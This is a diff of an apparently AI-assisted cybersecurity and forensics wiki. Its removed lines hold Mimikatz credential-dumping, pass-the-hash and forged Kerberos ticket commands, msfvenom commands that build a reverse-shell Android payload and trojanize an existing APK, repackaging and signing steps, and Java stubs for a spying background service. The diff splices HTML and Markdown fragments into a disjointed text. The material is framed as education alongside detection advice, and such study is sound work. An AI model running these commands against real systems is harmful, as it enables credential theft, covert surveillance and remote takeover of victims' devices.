-<p><strong>1. Password Extraction:</strong></p>
-<pre><code class="language-cmd"># Basic password dumping
-mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"
-
-# Extract specific authentication data
-sekurlsa::wdigest     # Windows Digest passwords
-sekurlsa::kerberos    # Kerberos tickets
-sekurlsa::msv         # NTLM hashes
-sekurlsa::tspkg       # TsPkg passwords
+<pre><code class="language-bash">exiftool image.jpg               # View all EXIF
+exiftool -GPS* image.jpg         # GPS data only
+exiftool -all= image.jpg         # Remove all metadata
 </code></pre>
-<p><strong>2. Pass-the-Hash Attacks:</strong></p>
-<pre><code class="language-cmd"># Use NTLM hash without cracking password
-sekurlsa::pth /user:Administrator /domain:COMPANY /ntlm:aad3b435b51404eeaad3b435b51404ee /run:cmd.exe
-</code></pre>
-<p><strong>3. Golden Ticket Attacks:</strong></p>
-<pre><code class="language-cmd"># Create forged Kerberos tickets
-kerberos::golden /user:FakeAdmin /domain:company.com /sid:S-1-5-21-1234567890-123456789-123456789 /krbtgt:aad3b435b51404eeaad3b435b51404ee /ticket:golden.kirbi
-</code></pre>
-<p><strong>4. Silver Ticket Attacks:</strong></p>
-<pre><code class="language-cmd"># Target specific services
-kerberos::golden /user:FakeUser /domain:company.com /sid:S-1-5-21-1234567890-123456789-123456789 /target:server01.company.com /service:cifs /rc4:hash /ticket:silver.kirbi
-</code></pre>
-<p><strong>Mimikatz Usage Scenarios:</strong></p>
-<p><strong>Legitimate Security Testing:</strong></p>
+<h3>🦠 Malware Knowledge</h3>
+<p><strong>Malware Types:</strong></p>
 <ul>
-<li><strong>Penetration Testing:</strong> Assess Windows credential security</li>
-<li><strong>Red Team Exercises:</strong> Simulate advanced persistent threats</li>
-<li><strong>Security Audits:</strong> Identify credential exposure vulnerabilities</li>
-<li><strong>Incident Response Training:</strong> Understand attacker techniques</li>
+<li><strong>Trojan</strong> – Disguised malware</li>
+<li><strong>Keylogger</strong> – Records keystrokes</li>
+<li><strong>Cryptominer</strong> – Uses resources for mining</li>
+<li><strong>Ransomware</strong> – Encrypts files for ransom</li>
+<li><strong>RAT</strong> – Remote Access Trojan</li>
 </ul>
-<p><strong>Malicious Usage:</strong></p>
+<p><strong>Document-Based Malware:</strong></p>
 <ul>
-<li><strong>Lateral Movement:</strong> Access other systems with stolen credentials</li>
-<li><strong>Persistence:</strong> Maintain access through forged tickets</li>
-<li><strong>Privilege Escalation:</strong> Obtain higher-level account access</li>
-<li><strong>Data Exfiltration:</strong> Access sensitive resources with admin credentials</li>
+<li>Malicious macros in Office docs</li>
+<li>PDF exploits</li>
+<li>Tools: oletools, pdfid, pdf-parser</li>
 </ul>
-<p><strong>Detection and Mitigation:</strong></p>
-<p><strong>Detection Methods:</strong></p>
-<pre><code class="language-powershell"># PowerShell detection script
-Get-WinEvent -FilterHashtable @{LogName='Security'; ID=4672} | 
-    Where-Object {$_.Message -match "SeTcbPrivilege|SeDebugPrivilege"}
-
-# Process monitoring
-Get-WinEvent -FilterHashtable @{LogName='Security'; ID=4688} | 
-    Where-Object {$_.Properties[5].Value -match "mimikatz|mimilib"}
-</code></pre>
-<p><strong>Mitigation Strategies:</strong></p>
+<h3>🔧 Forensic Tools Knowledge</h3>
+<p><strong>OS Forensics Tools:</strong></p>
 <ul>
-<li><strong>Credential Guard:</strong> Windows Defender Credential Guard</li>
-<li><strong>LSA Protection:</strong> Enable LSA (Local Security Authority) protection</li>
-<li><strong>Privilege Management:</strong> Limit admin account usage</li>
-<li><strong>Network Segmentation:</strong> Reduce lateral movement opportunities</li>
+<li><strong>Oxygen Forensics</strong> – Mobile/computer forensics</li>
+<li><strong>ADB</strong> – Android Debug Bridge</li>
+<li><strong>Belkasoft Evidence Center</strong> – Multi-platform forensics</li>
+<li><strong>Magnet AXIOM</strong> – Digital investigation platform</li>
 </ul>
-<h3><strong>🛠️ REMnux - The Ultimate Malware Analysis Toolkit</strong></h3>
-<p><strong>What is REMnux?</strong>
-REMnux is a Linux distribution specifically designed for reverse engineering and malware analysis. Created and maintained by Lenny Zeltser, it provides a comprehensive toolkit for security researchers.</p>
-<p><strong>Key Features:</strong></p>
-<p><strong>1. Pre-installed Analysis Tools:</strong></p>
+<p><strong>Belka GPT:</strong></p>
 <ul>
-<li><strong>Static Analysis:</strong> Ghidra, Radare2, objdump, strings, file</li>
-<li><strong>Dynamic Analysis:</strong> Volatility, YARA, Wireshark, tcpdump</li>
-<li><strong>Network Analysis:</strong> Burp Suite, mitmproxy, Netcat, Nmap</li>
-<li><strong>Document Analysis:</strong> oledump, pdf-parser, peepdf, oletools</li>
+<li>AI-powered analysis in Belkasoft</li>
+<li>Automated evidence interpretation</li>
+<li>Natural language queries for forensic data</li>
 </ul>
-<p><strong>2. Malware Sandboxing:</strong></p>
+<h3>🎯 VAPT &amp; Network Engineering</h3>
+<p><strong>OWASP Top 10:</strong></p>
 <ul>
-<li><strong>Cuckoo Sandbox:</strong> Automated malware analysis</li>
-<li><strong>CAPE Sandbox:</strong> Configuration and payload extraction</li>
-<li><strong>Hybrid Analysis Integration:</strong> Cloud-based analysis</li>
+<li>Web application security risks</li>
+<li>Essential for VAPT professionals</li>
+<li>Updated regularly</li>
+<li>🔗 <a href="https://owasp.org/www-project-top-ten/">OWASP Top 10</a></li>
 </ul>
-<p><strong>3. Memory Forensics:</strong></p>
+<p><strong>Network Engineering Basics:</strong></p>
 <ul>
-<li><strong>Volatility Framework:</strong> RAM dump analysis</li>
-<li><strong>Rekall:</strong> Advanced memory analysis</li>
-<li><strong>LiME:</strong> Linux Memory Extractor</li>
-</ul>
-<p><strong>REMnux Installation and Usage:</strong></p>
-<p><strong>Installation Options:</strong></p>
-<pre><code class="language-bash"># Download REMnux VM (recommended)
-wget https://remnux.org/get-remnux
-
-# Install on existing Ubuntu
-wget -O - https://remnux.org/get-remnux | sudo bash
-
-# Docker container
-docker pull remnux/remnux-distro:focal
-</code></pre>
-<p><strong>Common Analysis Workflows:</strong></p>
-<p><strong>PDF Malware Analysis:</strong></p>
-<pre><code class="language-bash"># Analyze suspicious PDF
-pdf-parser suspicious_document.pdf
-peepdf suspicious_document.pdf
-pdfid suspicious_document.pdf
-
-# Extract embedded objects
-pdf-parser -o 5 suspicious_document.pdf &gt; extracted_object.bin
-file extracted_object.bin
-</code></pre>
-<p><strong>Office Document Analysis:</strong></p>
-<pre><code class="language-bash"># Analyze malicious Word document
-oledump.py malicious_document.docx
-oleobj malicious_document.docx
-oleid malicious_document.docx
-
-# Extract VBA macros
-olevba malicious_document.docx
-</code></pre>
-<p><strong>Network Traffic Analysis:</strong></p>
-<pre><code class="language-bash"># Analyze malware network communication
-wireshark malware_traffic.pcap
-tcpdump -r malware_traffic.pcap -nn
-tshark -r malware_traffic.pcap -Y "dns or http"
-</code></pre>
-<p><strong>Memory Dump Analysis:</strong></p>
-<pre><code class="language-bash"># Volatility memory analysis
-volatility -f memory_dump.raw imageinfo
-volatility -f memory_dump.raw --profile=Win7SP1x64 pslist
-volatility -f memory_dump.raw --profile=Win7SP1x64 netscan
-volatility -f memory_dump.raw --profile=Win7SP1x64 malfind
-</code></pre>
-<p><strong>REMnux Specialized Tools:</strong></p>
-<p><strong>JavaScript Deobfuscation:</strong></p>
-<pre><code class="language-bash"># SpiderMonkey JavaScript engine
-js malicious_script.js
-
-# Rhino JavaScript engine
-rhino malicious_script.js
-
-# Box-js (behavioral analysis)
-box-js malicious_script.js
-</code></pre>
-<p><strong>Binary Analysis:</strong></p>
-<pre><code class="language-bash"># Ghidra project creation
-analyzeHeadless /tmp/ghidra_project ProjectName -import malware.exe -scriptPath /opt/ghidra/scripts -postScript analyze_binary.py
-
-# Radare2 analysis
-r2 -A malware.exe
-# Inside r2: aaa (analyze all), pdf (print disassembly function)
-</code></pre>
-<hr>
-<h2>📱 Mobile Security Concepts</h2>
-<h3><strong>🔋 WakeLock Abuse</strong></h3>
-<p><strong>What is WakeLock?</strong>
-WakeLock is an Android power management feature that allows applications to keep the device CPU, screen, or other components active even when the user is not actively using the device.</p>
-<p><strong>Legitimate WakeLock Uses:</strong></p>
-<ul>
-<li><strong>Media Players:</strong> Keep playing music when screen is off</li>
-<li><strong>Navigation Apps:</strong> Maintain GPS and display during driving</li>
-<li><strong>Alarm Clocks:</strong> Ensure alarms function when device sleeps</li>
-<li><strong>Video Calls:</strong> Prevent screen timeout during calls</li>
-</ul>
-<p><strong>Types of WakeLocks:</strong></p>
-<p><strong>1. CPU WakeLock (PARTIAL_WAKE_LOCK):</strong></p>
-<pre><code class="language-java">PowerManager powerManager = (PowerManager) getSystemService(Context.POWER_SERVICE);
-PowerManager.WakeLock wakeLock = powerManager.newWakeLock(
-    PowerManager.PARTIAL_WAKE_LOCK, "MyApp::MyWakeLockTag");
-wakeLock.acquire();
-// Keep CPU running
-wakeLock.release();
-</code></pre>
-<p><strong>2. Screen WakeLock (SCREEN_DIM_WAKE_LOCK, SCREEN_BRIGHT_WAKE_LOCK):</strong></p>
-<pre><code class="language-java">PowerManager.WakeLock wakeLock = powerManager.newWakeLock(
-    PowerManager.SCREEN_BRIGHT_WAKE_LOCK | PowerManager.ACQUIRE_CAUSES_WAKEUP,
-    "MyApp::ScreenWakeLock");
-wakeLock.acquire();
-// Keep screen on and bright
-wakeLock.release();
-</code></pre>
-<h3><strong>🦠 Malicious WakeLock Abuse:</strong></h3>
-<p><strong>Attack Scenarios:</strong></p>
-<p><strong>1. Battery Drain Attack:</strong></p>
-<pre><code class="language-java">// Malicious code that drains battery
-PowerManager.WakeLock wakeLock = powerManager.newWakeLock(
-    PowerManager.PARTIAL_WAKE_LOCK, "Malware::BackgroundMining");
-wakeLock.acquire();
-// Never release - keeps CPU active for cryptocurrency mining
-// No wakeLock.release() call = permanent battery drain
-</code></pre>
-<p><strong>2. Persistent Background Activity:</strong></p>
-<pre><code class="language-java">// Maintain network connections for C2 communication
-PowerManager.WakeLock wakeLock = powerManager.newWakeLock(
-    PowerManager.PARTIAL_WAKE_LOCK, "SystemService::NetworkKeepAlive");
-wakeLock.acquire();
-
-while (true) {
-    // Continuous communication with command &amp; control server
-    sendDataToC2Server();
-    receiveCommandsFromC2();
-    Thread.sleep(5000); // 5-second intervals
-}
-// Battery continuously drains for malicious communication
-</code></pre>
-<p><strong>3. Screen Overlay Attacks:</strong></p>
-<pre><code class="language-java">// Keep screen active for overlay attacks
-PowerManager.WakeLock screenWakeLock = powerManager.newWakeLock(
-    PowerManager.SCREEN_BRIGHT_WAKE_LOCK | PowerManager.ACQUIRE_CAUSES_WAKEUP,
-    "SystemUI::OverlayService");
-screenWakeLock.acquire();
-
-// Display fake system dialogs over legitimate apps
-showFakeSecurityDialog();
-captureUserCredentials();
-</code></pre>
-<h3><strong>🔍 Detecting WakeLock Abuse:</strong></h3>
-<p><strong>Android Forensic Analysis:</strong></p>
-<p><strong>1. Battery Usage Statistics:</strong></p>
-<pre><code class="language-bash"># ADB commands for battery analysis
-adb shell dumpsys batterystats | grep -A 10 "Wake lock usage"
-adb shell dumpsys batterystats | grep -A 5 "Top wake locks"
-
-# Identify apps with excessive wake lock usage
-adb shell dumpsys power | grep -A 20 "Wake Locks"
-</code></pre>
-<p><strong>2. Application Permission Analysis:</strong></p>
-<pre><code class="language-xml">&lt;!-- AndroidManifest.xml - Check for wake lock permissions --&gt;
-&lt;uses-permission android:name="android.permission.WAKE_LOCK" /&gt;
-&lt;uses-permission android:name="android.permission.DEVICE_POWER" /&gt;
-
-&lt;!-- Suspicious permission combinations --&gt;
-&lt;uses-permission android:name="android.permission.INTERNET" /&gt;
-&lt;uses-permission android:name="android.permission.WAKE_LOCK" /&gt;
-&lt;uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW" /&gt;
-</code></pre>
-<p><strong>3. Runtime WakeLock Monitoring:</strong></p>
-<pre><code class="language-bash"># Monitor active wake locks
-adb shell dumpsys power | grep -A 30 "PARTIAL_WAKE_LOCK"
-
-# Battery historian analysis
-python historian.py battery_dump.txt &gt; battery_analysis.html
-</code></pre>
-<p><strong>Forensic Indicators of Abuse:</strong></p>
-<ul>
-<li><strong>Excessive Battery Drain:</strong> Unusual power consumption patterns</li>
-<li><strong>Background Network Activity:</strong> Continuous data usage when app not active</li>
-<li><strong>Thermal Issues:</strong> Device heating due to constant CPU usage</li>
-<li><strong>Performance Degradation:</strong> Slow device response due to resource exhaustion</li>
-</ul>
-<h3><strong>📦 APK Manipulation</strong></h3>
-<p><strong>What is APK Manipulation?</strong>
-The process of modifying Android Application Package (APK) files to inject malicious code, bypass security measures, or alter application behavior.</p>
-<p><strong>Common Manipulation Techniques:</strong></p>
-<p><strong>1. Using Msfvenom (Metasploit Framework):</strong></p>
-<pre><code class="language-bash"># Generate malicious Android payload
-msfvenom -p android/meterpreter/reverse_tcp LHOST=attacker_ip LPORT=4444 -o malicious_payload.apk
-
-# Generate payload as raw binary for injection
-msfvenom -p android/meterpreter/reverse_tcp LHOST=192.168.1.100 LPORT=4444 -f raw -o payload.bin
-
-# Embed payload in existing APK
-msfvenom -p android/meterpreter/reverse_tcp LHOST=192.168.1.100 LPORT=4444 -x legitimate_app.apk -o trojanized_app.apk
-</code></pre>
-<p><strong>2. Manual APK Modification Process:</strong></p>
-<pre><code class="language-bash"># Decompile APK using apktool
-apktool d original_app.apk -o decompiled_app/
-
-# Navigate to decompiled directory
-cd decompiled_app/
-
-# Modify AndroidManifest.xml to add malicious permissions
-vim AndroidManifest.xml
-# Add: &lt;uses-permission android:name="android.permission.RECORD_AUDIO" /&gt;
-#      &lt;uses-permission android:name="android.permission.CAMERA" /&gt;
-
-# Inject malicious code into existing activity
-# Add malicious service to smali code
-cp malicious_service.smali smali/com/original/app/
-
-# Recompile modified APK
-cd ..
-apktool b decompiled_app/ -o modified_app.apk
-</code></pre>
-<p><strong>3. APK Signing with Jarsigner:</strong></p>
-<pre><code class="language-bash"># Generate keystore for signing
-keytool -genkey -v -keystore my-release-key.keystore -alias alias_name -keyalg RSA -keysize 2048 -validity 10000
-
-# Sign APK with jarsigner
-jarsigner -verbose -sigalg SHA1withRSA -digestalg SHA1 -keystore my-release-key.keystore modified_app.apk alias_name
-
-# Verify APK signature
-jarsigner -verify -verbose -certs modified_app.apk
-
-# Align APK for optimization (optional)
-zipalign -v 4 modified_app.apk aligned_modified_app.apk
-</code></pre>
-<p><strong>Advanced APK Manipulation:</strong></p>
-<p><strong>Code Injection Example:</strong></p>
-<pre><code class="language-java">// Original legitimate activity
-public class MainActivity extends AppCompatActivity {
-    @Override
-    protected void onCreate(Bundle savedInstanceState) {
-        super.onCreate(savedInstanceState);
-        setContentView(R.layout.activity_main);
-        
-        // Injected malicious code
-        startService(new Intent(this, MaliciousService.class));
-    }
-}
-
-// Malicious service (added to APK)
-public class MaliciousService extends Service {
-    @Override
-    public int onStartCommand(Intent intent, int flags, int startId) {
-        // Background malicious activities
-        new Thread(() -&gt; {
-            while (true) {
-                sendLocationData();
-                recordAudio();
-                capturePhotos();
-                try { Thread.sleep(60000); } catch (InterruptedException e) {}
-            }
-        }).start();
-        
-        return START_STICKY; // Restart if killed
-    }
-    
-    @Override
-    public IBinder onBind(Intent intent) {
-        return null;
-    }
-}
-</code></pre>
-<h3><strong>🔍 APK Forensic Analysis:</strong></h3>
-<p><strong>Static Analysis Tools:</strong></p>
-<pre><code class="language-bash"># JADX - Java decompiler
-jadx-gui suspicious_app.apk
-
-# APK Analyzer (Android Studio)
-# File &gt; Profile or Debug APK &gt; Select APK
-
-# VirusTotal API analysis
-curl -X POST 'https://www.virustotal.com/vtapi/v2/file/scan' \
-     -F 'key=YOUR_API_KEY' \
-     -F 'file=@suspicious_app.apk'
-</code></pre>
-<p><strong>Dynamic Analysis:</strong></p>
-<pre><code class="language-bash"># Install APK on emulator/device
-adb install suspicious_app.apk
-
-# Monitor system calls
-adb shell strace -p $(adb shell pidof com.suspicious.app)
-
-# Network traffic monitoring
-adb shell tcpdump -i any -w /sdcard/traffic.pcap
-adb pull /sdcard/traffic.pcap
-
-# File system monitoring
-adb shell inotifywait -m -r /sdcard /data/data/com.suspicious.app
-</code></pre>
-<p><strong>Indicators of Malicious Modification:</strong></p>
-<ul>
-<li><strong>Excessive Permissions:</strong> Requesting unnecessary dangerous permissions</li>
-<li><strong>Code Obfuscation:</strong> Heavily obfuscated or encrypted code sections</li>
-<li><strong>Network Communication:</strong> Unexpected connections to external servers</li>
-<li><strong>File System Access:</strong> Unusual file read/write patterns</li>
-<li><strong>Signature Mismatch:</strong> Different signature than original developer</li>
+<li>All network protocols (TCP/IP, DNS, DHCP, etc.)</li>
+<li>Firewall configuration</li>
+<li>Rule creation and management</li>
+<li>ACL (Access Control Lists)</li>
 </ul>
 <hr>
 <h2>📚 Additional Resources</h2>
@@ -939,35 +267,63 @@ adb shell inotifywait -m -r /sdcard /data/data/com.suspicious.app
 <li><strong>Tools:</strong> 100+ pre-installed analysis tools</li>
 <li><strong>Documentation:</strong> Extensive guides and tutorials</li>
 </ul>
-<h3><strong>🎓 Professional Development:</strong></h3>
-<p><strong>Certifications:</strong></p>
+<p><strong>XDA Forums</strong></p>
 <ul>
-<li><strong>GCIH:</strong> GIAC Certified Incident Handler</li>
+<li><strong>URL:</strong> https://www.xda-developers.com/</li>
+<li><strong>Purpose:</strong> Mobile forensics and Android development</li>
+<li><strong>Content:</strong> Latest updates, exploits, forensic techniques</li>
+<li><strong>Value:</strong> Community-driven mobile security knowledge</li>
+</ul>
+<h3><strong>🎓 Professional Development:</strong></h3>
+<p><strong>DFIR Certifications:</strong></p>
+<ul>
+<li><strong>GCFE:</strong> GIAC Certified Forensic Examiner</li>
 <li><strong>GCFA:</strong> GIAC Certified Forensic Analyst</li>
 <li><strong>GCTI:</strong> GIAC Cyber Threat Intelligence</li>
-<li><strong>CISSP:</strong> Certified Information Systems Security Professional</li>
+<li><strong>EnCE:</strong> EnCase Certified Examiner</li>
+</ul>
+<p><strong>SOC Operations:</strong></p>
+<ul>
+<li><strong>GCIH:</strong> GIAC Certified Incident Handler</li>
+<li><strong>CySA+:</strong> CompTIA Cybersecurity Analyst</li>
+<li><strong>Security+:</strong> CompTIA Security+</li>
+</ul>
+<p><strong>VAPT:</strong></p>
+<ul>
+<li><strong>OSCP:</strong> Offensive Security Certified Professional</li>
 <li><strong>CEH:</strong> Certified Ethical Hacker</li>
+<li><strong>eWPT:</strong> eLearnSecurity Web Penetration Tester</li>
 </ul>
 <p><strong>Online Training Platforms:</strong></p>
 <ul>
 <li><strong>Cybrary:</strong> Free cybersecurity training</li>
 <li><strong>Pluralsight:</strong> Technology skill development</li>
-<li><strong>Linux Academy:</strong> Cloud and Linux training</li>
-<li><strong>SANS OnDemand:</strong> Professional security training</li>
+<li><strong>TryHackMe:</strong> Gamified cybersecurity learning</li>
+<li><strong>HackTheBox:</strong> Penetration testing labs</li>
 </ul>
 <p><strong>Practice Environments:</strong></p>
 <ul>
 <li><strong>VulnHub:</strong> Vulnerable VMs for practice</li>
-<li><strong>TryHackMe:</strong> Gamified cybersecurity learning</li>
-<li><strong>HackTheBox:</strong> Penetration testing labs</li>
-<li><strong>OverTheWire:</strong> Wargames for security skills</li>
+<li><strong>TryHackMe:</strong> Gamified learning</li>
+<li><strong>HackTheBox:</strong> CTF challenges</li>
+<li><strong>OverTheWire:</strong> Wargames</li>
 </ul>
 <hr>
 <p><strong>⚠️ Legal Disclaimer:</strong>
 This wiki is intended for <strong>educational purposes only</strong>. All tools, techniques, and examples should only be used on systems you own or have explicit written permission to test. Unauthorized use of these techniques may violate local, state, and federal laws. Always follow responsible disclosure practices and obtain proper authorization before conducting any security testing.</p>
 <p><strong>📜 License:</strong> This content is provided under the MIT License for educational and research purposes.</p>
-<p><strong>🔄 Last Updated:</strong> January 2024</p>
-<hr></body></html><!--EndFragment-->
+<p><strong>🔄 Last Updated:</strong> December 2024</p>
+<hr>
+<p><strong>🎓 Continuous Learning:</strong></p>
+<ul>
+<li>Stay updated with latest CVEs</li>
+<li>Practice in legal lab environments</li>
+<li>Join security communities</li>
+<li>Contribute to open-source tools</li>
+<li>Maintain ethical standards</li>
+</ul>
+<hr>
+<p><em>Maintained by: Cybersecurity Research Community</em></p></body></html><!--EndFragment-->
 </body>
 </html># 🔍 Digital Forensics & Cybersecurity Wiki
 
@@ -975,27 +331,32 @@ A comprehensive wiki-style reference guide covering **Digital Forensics (DF)**, 
 
 ## 📋 Table of Contents
 
-* [[📘 Basic Concepts](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#-basic-concepts)](#-basic-concepts)
-* [[🔗 Chain of Custody (CoC)](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#-chain-of-custody-coc)](#-chain-of-custody-coc)
-* [[🛡️ Security vs Privacy](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#%EF%B8%8F-security-vs-privacy)](#️-security-vs-privacy)
-* [[🎭 Threat Types & Attack Vectors](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#-threat-types--attack-vectors)](#-threat-types--attack-vectors)
-* [[🛠️ Forensics Tools & Techniques](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#%EF%B8%8F-forensics-tools--techniques)](#️-forensics-tools--techniques)
-* [[🦠 Malware Analysis](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#-malware-analysis)](#-malware-analysis)
-* [[💾 Data Acquisition](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#-data-acquisition)](#-data-acquisition)
-* [[🔄 Forensic Lifecycle](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#-forensic-lifecycle)](#-forensic-lifecycle)
-* [[🚨 STRIDE Framework](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#-stride-framework)](#-stride-framework)
-* [[🧰 Essential Tools List](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#-essential-tools-list)](#-essential-tools-list)
-* [[🖥️ Windows Security & Authentication](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#%EF%B8%8F-windows-security--authentication)](#️-windows-security--authentication)
-* [[🕵️ Anti-Forensics Techniques](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#-anti-forensics-techniques)](#-anti-forensics-techniques)
-* [[📧 Email Headers](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#-email-headers)](#-email-headers)
-* [[💾 Linux File Systems](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#-linux-file-systems)](#-linux-file-systems)
-* [[🗂️ Windows Registry & Forensics Artifacts](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#%EF%B8%8F-windows-registry--forensics-artifacts)](#️-windows-registry--forensics-artifacts)
-* [[💻 CMD vs PowerShell](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#-cmd-vs-powershell)](#-cmd-vs-powershell)
-* [[📊 Windows Activity Monitoring](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#-windows-activity-monitoring)](#-windows-activity-monitoring)
-* [[🐍 Lua Programming Language](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#-lua-programming-language)](#-lua-programming-language)
-* [[🔧 Advanced Attack Tools](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#-advanced-attack-tools)](#-advanced-attack-tools)
-* [[📱 Mobile Security Concepts](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#-mobile-security-concepts)](#-mobile-security-concepts)
-* [[📚 Additional Resources](https://claude.ai/chat/1d45769f-fd69-4161-88bc-19e70e583aa2#-additional-resources)](#-additional-resources)
+* [[📘 Basic Concepts](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-basic-concepts)](#-basic-concepts)
+* [[🔗 Chain of Custody (CoC)](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-chain-of-custody-coc)](#-chain-of-custody-coc)
+* [[🛡️ Security vs Privacy](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#%EF%B8%8F-security-vs-privacy)](#️-security-vs-privacy)
+* [[🎭 Threat Types & Attack Vectors](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-threat-types--attack-vectors)](#-threat-types--attack-vectors)
+* [[🛠️ Forensics Tools & Techniques](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#%EF%B8%8F-forensics-tools--techniques)](#️-forensics-tools--techniques)
+* [[🦠 Malware Analysis](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-malware-analysis)](#-malware-analysis)
+* [[💾 Data Acquisition](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-data-acquisition)](#-data-acquisition)
+* [[🔄 Forensic Lifecycle](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-forensic-lifecycle)](#-forensic-lifecycle)
+* [[🚨 STRIDE Framework](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-stride-framework)](#-stride-framework)
+* [[🧰 Essential Tools List](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-essential-tools-list)](#-essential-tools-list)
+* [[🖥️ Windows Security & Authentication](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#%EF%B8%8F-windows-security--authentication)](#️-windows-security--authentication)
+* [[🕵️ Anti-Forensics Techniques](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-anti-forensics-techniques)](#-anti-forensics-techniques)
+* [[📧 Email Headers](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-email-headers)](#-email-headers)
+* [[💾 Linux File Systems](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-linux-file-systems)](#-linux-file-systems)
+* [[🗂️ Windows Registry & Forensics Artifacts](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#%EF%B8%8F-windows-registry--forensics-artifacts)](#️-windows-registry--forensics-artifacts)
+* [[💻 CMD vs PowerShell](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-cmd-vs-powershell)](#-cmd-vs-powershell)
+* [[📊 Windows Activity Monitoring](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-windows-activity-monitoring)](#-windows-activity-monitoring)
+* [[💻 System Internals & Memory Concepts](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-system-internals--memory-concepts)](#-system-internals--memory-concepts)
+* [[🐍 Lua Programming Language](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-lua-programming-language)](#-lua-programming-language)
+* [[🔧 Advanced Attack Tools](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-advanced-attack-tools)](#-advanced-attack-tools)
+* [[📱 Mobile Forensics](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-mobile-forensics)](#-mobile-forensics)
+* [[🌐 Network Forensics](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-network-forensics)](#-network-forensics)
+* [[🏢 Enterprise Security](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-enterprise-security)](#-enterprise-security)
+* [[🎯 SOC Operations](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-soc-operations)](#-soc-operations)
+* [[🔍 DFIR Interview Preparation](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-dfir-interview-preparation)](#-dfir-interview-preparation)
+* [[📚 Additional Resources](https://claude.ai/chat/e4a46ff7-6539-4d7d-b015-ac3a31eb446d#-additional-resources)](#-additional-resources)
 
 ---
 
@@ -1080,6 +441,20 @@ Tools Used: Write blocker, imaging workstation
 Hash (Post-imaging): 5d41402abc4b2a76b9719d911017c592 [VERIFIED]
 ```
 
+### **📋 Forensics Inquiry Checklist**
+
+When conducting forensics investigations:
+
+1. **Inventory Management**
+   - Asset list with IP addresses
+   - MAC addresses
+   - Device types and locations
+
+2. **Critical Device Identification**
+   - Any device with business impact = critical device
+   - Senior management typically decides criticality
+   - Document business impact assessment
+
 ---
 
 ## 🛡️ Security vs Privacy
@@ -1113,6 +488,21 @@ Hash (Post-imaging): 5d41402abc4b2a76b9719d911017c592 [VERIFIED]
 
 ### 🦠 Malware Categories
 
+**File-based Malware**
+- Traditional malware stored as files on disk
+- Requires file system interaction
+- Easier to detect with signature-based antivirus
+
+**File-less Malware**
+- Resides in memory only
+- Uses legitimate system tools (PowerShell, WMI)
+- Harder to detect and investigate
+
+**0-Click Malware**
+- Requires no user interaction
+- Exploits vulnerabilities automatically
+- High severity threat vector
+
 **Trojan Horse:**
 - **What:** Malicious software disguised as legitimate programs
 - **Behavior:** Appears harmless but performs malicious actions in background
@@ -1130,6 +520,11 @@ Hash (Post-imaging): 5d41402abc4b2a76b9719d911017c592 [VERIFIED]
 - **Behavior:** Operates at kernel level, modifies system calls
 - **Example:** Hiding processes, network connections, or files from administrators
 - **Detection:** Specialized anti-rootkit tools, behavioral monitoring
+
+**Specific Types:**
+- **Keylogger** – Records keystrokes
+- **Crypto Miners** – Uses resources for cryptocurrency mining
+- **RAT (Remote Access Trojan)** – Remote system control
 
 ### 🎣 Phishing Attacks
 
@@ -1306,9 +701,11 @@ https.proxy on
 
 ## 🦠 Malware Analysis
 
-### 🔍 Static Analysis
